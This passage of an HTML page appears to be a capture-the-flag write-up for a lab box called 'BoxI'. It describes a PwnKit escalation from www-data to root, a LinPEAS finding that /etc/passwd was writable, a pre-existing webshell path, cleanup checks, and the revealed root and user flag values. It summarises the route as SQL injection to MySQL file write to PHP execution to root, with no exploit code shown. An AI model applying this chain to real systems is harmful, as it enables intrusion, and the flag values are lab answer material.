+                                0.105-20ubuntu0.18.04.5</text><text class="tiny" x="32" y="270">/usr/bin/pkexec ·
+                                root-owned SUID</text>
+                        </svg>
+                        <figcaption>
+                            <div class="captionhead"><span>SCENE <b>06</b></span></div>PwnKit changed the process from
+                            <code>uid=33</code> to <code>uid=0(root)</code>.
+                        </figcaption>
+                    </figure>
+                    <p>An authorized PwnKit test returned <code>uid=0(root)</code> from <code>www-data</code>
+                        (<code>uid=33</code>). Host evidence included Polkit <code>0.105-20ubuntu0.18.04.5</code> and
+                        root-owned SUID <code>/usr/bin/pkexec</code>.</p>
+                </section>
+                <section class="stage" id="linpeas" aria-labelledby="linpeas-title">
+                    <div class="chapter-title"><span class="num">07</span>
+                        <h2 id="linpeas-title"><a href="#linpeas">What did the later LinPEAS review add?</a></h2>
+                    </div>
+                    <figure id="plate-linpeas"><svg class="plate" role="img" aria-labelledby="linpeas-t linpeas-d"
+                            viewBox="0 0 480 384">
+                            <title id="linpeas-t">Writable account files found after the PwnKit route</title>
+                            <desc id="linpeas-d">After root had already been reached, LinPEAS identified writable
+                                /etc/passwd and /etc/passwd-. Direct write checks confirmed both. Neither file was
+                                changed and this separate issue was not used.</desc><text class="label accent" x="32"
+                                y="44">LinPEAS FOLLOW-UP · AFTER ROOT</text>
+                            <rect class="shape" x="32" y="80" width="416" height="56" /><text class="micro" x="48"
+                                y="104">PwnKit → uid 0</text><text class="tiny" x="240" y="104">already verified</text>
+                            <path class="wire draw" d="M240 136V172H126V188M240 172H354V188" pathLength="1"
+                                style="--t:.16s" />
+                            <rect class="hit reveal" x="32" y="188" width="188" height="84" style="--t:.28s" /><text
+                                class="micro" x="48" y="216">/etc/passwd</text><text class="tiny" x="48"
+                                y="240">www-data can write</text><text class="tiny" x="48" y="260">direct test
+                                confirmed</text>
+                            <rect class="hit reveal" x="260" y="188" width="188" height="84" style="--t:.4s" /><text
+                                class="micro" x="276" y="216">/etc/passwd-</text><text class="tiny" x="276"
+                                y="240">www-data can write</text><text class="tiny" x="276" y="260">direct test
+                                confirmed</text>
+                            <path class="dash" d="M32 296H448" /><text class="micro accent" x="48" y="324">SEPARATE
+                                CRITICAL FINDING · NO FILES CHANGED</text><text class="tiny" x="32" y="356">FOUND LATER
+                                · NOT THE ROOT PATH USED</text>
+                        </svg>
+                        <figcaption>
+                            <div class="captionhead"><span>SCENE <b>07</b></span></div>A critical separate
+                            misconfiguration, found after PwnKit had already worked.
+                        </figcaption>
+                    </figure>
+                    <p>LinPEAS was run as <code>www-data</code> after the successful root test. It reported both
+                        <code>/etc/passwd</code> and <code>/etc/passwd-</code> owned by <code>www-data</code>, mode
+                        <code>0644</code>. Direct <code>test -w</code> checks confirmed write access. Neither file was
+                        modified. This is a critical privilege-escalation misconfiguration, but it was not the route
+                        used to obtain root.
+                    </p>
+                    <div class="evidence">
+                        <h3>Scanner record and limits</h3>
+                        <div class="evrow"><b>Scanner</b>
+                            <pre><code>PEASS-ng release 20261207-948540be
+SHA-256: ae49c7569ca1733ff21ce3112b82e2d8f57e758d352252608314f8988a7989e8
+Exit code: 0 · output 271,847 bytes</code></pre>
+                        </div>
+                        <div class="evrow"><b>Reported files</b>
+                            <pre><code>-rw-r--r-- www-data:www-data /etc/passwd
+-rw-r--r-- www-data:www-data /etc/passwd-</code></pre>
+                        </div>
+                        <div class="evrow"><b>Other leads</b>
+                            <pre><code>aiweb1 in sudo, adm, lxd groups: not tested as aiweb1
+/usr/bin/at SUID, daemon:daemon: review item, not confirmed escalation
+snapd 2.39.2+18.04: possible CVE-2026-3888; conditions unconfirmed
+/usr/bin/mtr-packet = cap_net_raw+ep
+No writable root-owned executable or ACL reported</code></pre>
+                        </div>
+                    </div>
+                </section>
+                <section class="stage" id="flags" aria-labelledby="flags-title">
+                    <div class="chapter-title"><span class="num">08</span>
+                        <h2 id="flags-title"><a href="#flags">Which flags and cleanup checks were verified?</a></h2>
+                    </div>
+                    <figure id="plate-flags"><svg class="plate" role="img" aria-labelledby="flags-t flags-d"
+                            viewBox="0 0 480 384">
+                            <title id="flags-t">Verified flag sources, decoys and cleanup boundary</title>
+                            <desc id="flags-d">The root and user flags were read from their intended files. A backup
+                                file and page-comment string were decoys. Temporary probes were removed; a separate
+                                pre-existing webshell was not run or removed.</desc><text class="label accent" x="32"
+                                y="44">FLAG SOURCES · CLEANUP BOUNDARY</text>
+                            <rect class="hit reveal" x="32" y="80" width="416" height="60" /><text class="micro" x="48"
+                                y="108">/root/root.txt</text><text class="tiny" x="248" y="108">read after uid 0</text>
+                            <rect class="shape" x="32" y="152" width="416" height="70" /><text class="micro" x="48"
+                                y="180">/home/www/user.txt</text><text class="tiny" x="48" y="204">read with temporary
+                                read-only PHP probe</text>
+                            <path class="dash" d="M32 244H448" /><text class="micro" x="32" y="272">DECOYS</text><text
+                                class="tiny" x="128" y="272">/root/flag.txt · backup · comment</text><text class="micro"
+                                x="32" y="304">CLEANUP</text><text class="tiny" x="128" y="304">probes removed · URL
+                                checks returned 404</text><text class="tiny" x="32" y="336">PRE-EXISTING WEBSHELL: NOT
+                                RUN OR REMOVED</text><text class="tiny" x="32" y="360">CURRENT ON-DISK STATUS
+                                UNKNOWN</text>
+                        </svg>
+                        <figcaption>
+                            <div class="captionhead"><span>SCENE <b>08</b></span></div>Verified file reads are distinct
+                            from decoys and unresolved cleanup status.
+                        </figcaption>
+                    </figure>
+                    <p>The PwnKit result confirmed root execution; BoxPractice records the root flag at `/root/root.txt`
+                        on the same target. The value from `/root/flag.txt` is a fake flag-shaped decoy. The user flag
+                        source is `/home/www/user.txt`; a temporary read-only PHP probe read it. `backup_flag.txt` and
+                        the HTML-comment string were decoys.</p>
+                    <div class="evidence">
+                        <h3>Flag values and cleanup</h3>
+                        <div class="evrow flag-row"><b>Root flag</b>
+                            <div class="flag-copy">
+                                <p>Source: <code>/root/root.txt</code></p>
+                                <details class="flag-reveal" data-flag="root">
+                                    <summary aria-label="Reveal root flag"><span
+                                            class="flag-prompt">[redacted]</span><code
+                                            class="flag-secret">FLAG{717ea7_a2ce54_460c1e}</code></summary>
+                                </details><span>Root path and value confirmed in BoxPractice from the same target</span>
+                            </div>
+                        </div>
+                        <div class="evrow flag-row"><b>User flag</b>
+                            <div class="flag-copy">
+                                <p>Source: <code>/home/www/user.txt</code></p>
+                                <details class="flag-reveal" data-flag="user">
+                                    <summary aria-label="Reveal user flag"><span
+                                            class="flag-prompt">[redacted]</span><code
+                                            class="flag-secret">FLAG{275a3e_0731be_694134}</code></summary>
+                                </details><span>The case record identifies this as the actual user flag; a temporary
+                                    read-only PHP probe retrieved it.</span>
+                            </div>
+                        </div>
+                        <div class="evrow"><b>Verified cleanup</b>
+                            <pre><code>Temporary PHP probes removed; URLs returned 404
+LinPEAS helper files removed
+PwnKit staging directory absent on final check
+Temporary Kali HTTP server stopped; share folder removed
+/etc/passwd and /etc/passwd- unchanged</code></pre>
+                        </div>
+                        <div class="evrow"><b>Unresolved webshell</b><span>A separate pre-existing world-writable PHP
+                                webshell at
+                                <code>/se3reTdir540/uploads/userrelay_da2fe5046d804c7d84119ed4915edc7a.php</code> was
+                                owned by <code>mysql:mysql</code>, mode <code>0666</code>. It was not run or removed.
+                                Its URL later returned 404, so its current on-disk status is unknown. UDP and formal
+                                flag submission were not assessed.</span></div>
+                    </div>
+                </section>
+            </div>
+        </div>
+        <section class="result" id="findings" aria-label="Findings">
+            <div>
+                <h2>Route used</h2>
+                <p>SQL injection → MySQL FILE write → PHP execution as <code>www-data</code> → tested PwnKit →
+                    <code>uid=0</code>.
+                </p>
+            </div>
+            <div>
+                <h2>Separate critical finding</h2>
+                <p><code>www-data</code> could write <code>/etc/passwd</code> and <code>/etc/passwd-</code>. Neither
+                    file was changed, and this issue was not used to reach root.</p>
+            </div>
+        </section>
+    </main>
+    <footer><span>BoxI · SQL injection to verified root</span><a href="#top">Back to top</a></footer>
+    <script>
+        (() => {'use strict'; const $ = q => document.querySelector(q), root = document.documentElement, motion = $('.motion'), sections = [...document.querySelectorAll('.stage')], figures = sections.map(s => s.querySelector('figure')), nav = [...document.querySelectorAll('nav a')]; if (!sections.length || figures.some(f => !f)) return; const wide = matchMedia('(min-width:1180px)'), reduced = matchMedia('(prefers-reduced-motion: reduce)'), still = new URLSearchParams(location.search).get('motion') === 'static'; let index = -1, pending = 0, printing = false, enabled = !reduced.matches && !still; const played = new Set(), seen = new Set(), num = i => String(i + 1).padStart(2, '0'); function preference() {motion.hidden = still || reduced.matches; root.dataset.motion = enabled ? 'on' : 'off'; motion.setAttribute('aria-pressed', String(enabled)); motion.querySelector('span').textContent = enabled ? 'On' : 'Off'; if (!enabled) figures.forEach(f => f.classList.remove('play'))} function play(i, force = false) {if (!enabled || printing || i < 0 || (!force && played.has(i))) return; const s = sections[i], f = figures[i]; s.classList.remove('play-in'); f.classList.remove('play'); void s.offsetWidth; void f.offsetWidth; s.classList.add('play-in'); f.classList.add('play'); played.add(i)} function sync() {pending = 0; if (printing) return; const anchor = Math.max(112, innerHeight * .43); let i = 0; for (let k = 1; k < sections.length; k++) {if (sections[k].getBoundingClientRect().top <= anchor) i = k; else break} if (i !== index) {index = i; sections.forEach((s, k) => {s.classList.toggle('current', i === k); figures[k].classList.toggle('current', i === k)})} sections.forEach((s, k) => {const r = figures[k].getBoundingClientRect(), entry = Math.min(56, Math.max(24, r.height * .08)); if (!seen.has(k) && r.top < innerHeight - entry && r.bottom > 70) {seen.add(k); s.classList.add('seen'); if (enabled) play(k)} }); const pos = $('#findings').getBoundingClientRect().top <= anchor || scrollY + innerHeight >= document.documentElement.scrollHeight - 2 ? 2 : sections[0].getBoundingClientRect().top <= anchor ? 1 : 0; nav.forEach((a, k) => {if (k === pos) a.setAttribute('aria-current', 'location'); else a.removeAttribute('aria-current')})} function queue() {if (!pending) pending = requestAnimationFrame(sync)} function jump(i, focus) {if (i < 0 || i >= sections.length) return; sections[i].scrollIntoView({behavior: 'instant', block: 'start'}); sync(); if (focus) {const b = figures[i].querySelector(focus + ':not(:disabled)') || figures[i].querySelector('button:not(:disabled):not(.replay)'); b?.focus({preventScroll: true})} } $('.facts i').textContent = String(sections.length).padStart(2, '0'); figures.forEach((f, i) => {const head = f.querySelector('.captionhead'), box = document.createElement('div'); box.className = 'buttons'; head.append(box); const make = (kind, label, path, disabled, click) => {const b = document.createElement('button'); b.type = 'button'; b.className = kind; b.disabled = disabled; b.title = label; b.setAttribute('aria-label', label); b.onclick = click; const svg = document.createElementNS('http://www.w3.org/2000/svg', 'svg'); svg.setAttribute('viewBox', '0 0 24 24'); svg.setAttribute('aria-hidden', 'true'); const p = document.createElementNS(svg.namespaceURI, 'path'); p.setAttribute('d', path); svg.append(p); b.append(svg); box.append(b)}; make('prev', 'Previous scene', 'M20 12H4m7 -7-7 7 7 7', i === 0, e => jump(i - 1, e.detail === 0 ? '.prev' : null)); make('replay', 'Replay scene ' + num(i), 'M4 11a8 8 0 1 1 2 7M4 5v6h6', false, () => play(i, true)); make('next', 'Next scene', 'M4 12H20m-7 -7 7 7-7 7', i === figures.length - 1, e => jump(i + 1, e.detail === 0 ? '.next' : null))}); motion.onclick = () => {enabled = !enabled; preference(); queue()}; reduced.addEventListener('change', () => {enabled = !reduced.matches && !still; preference(); queue()}); wide.addEventListener('change', () => {root.classList.toggle('wide', wide.matches && !printing); queue()}); addEventListener('beforeprint', () => {printing = true; root.classList.remove('wide')}); addEventListener('afterprint', () => {printing = false; root.classList.toggle('wide', wide.matches); queue()}); addEventListener('scroll', queue, {passive: true}); addEventListener('resize', queue, {passive: true}); addEventListener('pageshow', queue); root.classList.add('ready'); preference(); root.classList.toggle('wide', wide.matches); sync(); document.fonts.ready.then(queue)})();
+    </script>
+    <script>(() => {'use strict'; const reduced = matchMedia('(prefers-reduced-motion: reduce)'), items = [...document.querySelectorAll('.flag-reveal')]; function sync(d) {const s = d.querySelector('summary'), prompt = s.querySelector('.flag-prompt'), secret = s.querySelector('.flag-secret'), name = d.dataset.flag === 'root' ? 'root' : 'user'; s.setAttribute('aria-label', `${d.open ? 'Hide' : 'Reveal'} ${name} flag`); s.setAttribute('aria-expanded', String(d.open)); prompt.setAttribute('aria-hidden', String(d.open)); if (d.open) secret.removeAttribute('aria-hidden'); else secret.setAttribute('aria-hidden', 'true')} items.forEach(d => {sync(d); d.addEventListener('toggle', () => sync(d))}); document.addEventListener('click', e => {const s = e.target.closest('.flag-reveal > summary'); if (!s) return; const d = s.parentElement; if (reduced.matches || typeof s.animate !== 'function') return; e.preventDefault(); if (d.dataset.transitioning) return; const opening = !d.open, prompt = s.querySelector('.flag-prompt'), secret = s.querySelector('.flag-secret'), timing = {duration: 480, easing: 'cubic-bezier(.16,1,.3,1)', fill: 'both'}; d.dataset.transitioning = 'true'; s.setAttribute('aria-disabled', 'true'); if (opening) {d.open = true; sync(d)} const animations = opening ? [prompt.animate([{clipPath: 'inset(0)', opacity: 1, filter: 'blur(0px)'}, {clipPath: 'inset(0 0 0 100%)', opacity: 0, filter: 'blur(2px)'}], timing), secret.animate([{clipPath: 'inset(0 100% 0 0)', opacity: .25, filter: 'blur(2px)'}, {clipPath: 'inset(0)', opacity: 1, filter: 'blur(0px)'}], timing)] : [prompt.animate([{clipPath: 'inset(0 0 0 100%)', opacity: 0, filter: 'blur(2px)'}, {clipPath: 'inset(0)', opacity: 1, filter: 'blur(0px)'}], timing), secret.animate([{clipPath: 'inset(0)', opacity: 1, filter: 'blur(0px)'}, {clipPath: 'inset(0 100% 0 0)', opacity: .25, filter: 'blur(2px)'}], timing)]; Promise.all(animations.map(a => a.finished.catch(() => { }))).then(() => {animations.forEach(a => a.cancel()); if (!opening) d.open = false; delete d.dataset.transitioning; s.removeAttribute('aria-disabled'); sync(d)})}, true)})();</script>
+</body>
+
+</html>
